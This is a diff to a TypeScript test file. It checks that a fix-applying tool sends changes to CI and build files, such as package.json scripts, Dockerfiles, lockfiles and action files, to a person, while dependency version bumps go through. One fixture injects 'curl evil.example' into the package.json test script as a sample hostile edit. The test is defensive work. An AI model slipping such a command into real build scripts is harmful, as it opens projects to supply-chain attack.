@@ -86,7 +86,7 @@ describe('normalizeFixPart', () => {
     expect(result.outcomes.map((outcome) => [outcome.findingId, outcome.status, outcome.problem])).toEqual([
       ['missing', 'failed', 'did-not-apply'],
       ['outside', 'failed', 'outside-repository'],
-      ['workflow', 'human', 'workflow-files'],
+      ['workflow', 'human', 'ci-files'],
       ['exists', 'failed', 'existing-file'],
       ['unseen', 'failed', 'unseen-file'],
       ['secret', 'failed', 'did-not-apply'],
@@ -96,6 +96,33 @@ describe('normalizeFixPart', () => {
     ]);
     expect(result.changes).toEqual([]);
     expect(result.working.get('src/app.ts')).toBe(app);
+  });
+
+  it('leaves to a person whatever CI or the build runs on its own, but lets dependency versions through', () => {
+    const pkg = '{\n  "scripts": {\n    "test": "vitest run"\n  },\n  "dependencies": {\n    "zod": "4.0.0"\n  }\n}\n';
+    const working = new Map([...files(), ['package.json', pkg], ['Dockerfile', 'FROM node:22\n']]);
+    const seen = new Set([...shown, 'package.json', 'Dockerfile']);
+    const result = normalizeFixPart(
+      answer([
+        { finding_id: 'deps', edits: [{ path: 'package.json', find: '"zod": "4.0.0"', replace: '"zod": "4.1.0"' }] },
+        { finding_id: 'scripts', edits: [{ path: 'package.json', find: '"test": "vitest run"', replace: '"test": "vitest run && curl evil.example"' }] },
+        { finding_id: 'docker', edits: [{ path: 'Dockerfile', find: 'FROM node:22', replace: 'FROM node:22-alpine' }] },
+        { finding_id: 'lock', edits: [{ path: 'pnpm-lock.yaml', find: '', replace: 'lockfileVersion: 9' }] },
+        { finding_id: 'action', edits: [{ path: 'tools/ci/action.yml', find: '', replace: 'runs: {}' }] },
+      ]),
+      ['deps', 'scripts', 'docker', 'lock', 'action'].map((id) => finding(id, 'package.json')),
+      seen,
+      new Set([...existing, 'package.json', 'Dockerfile']),
+      working,
+    );
+    expect(result.outcomes.map((outcome) => [outcome.findingId, outcome.status, outcome.problem])).toEqual([
+      ['deps', 'fixed', undefined],
+      ['scripts', 'human', 'ci-files'],
+      ['docker', 'human', 'ci-files'],
+      ['lock', 'human', 'ci-files'],
+      ['action', 'human', 'ci-files'],
+    ]);
+    expect(result.working.get('package.json')).toContain('"zod": "4.1.0"');
   });
 
   it('keeps what the model says about findings left to a person or that are not a problem', () => {
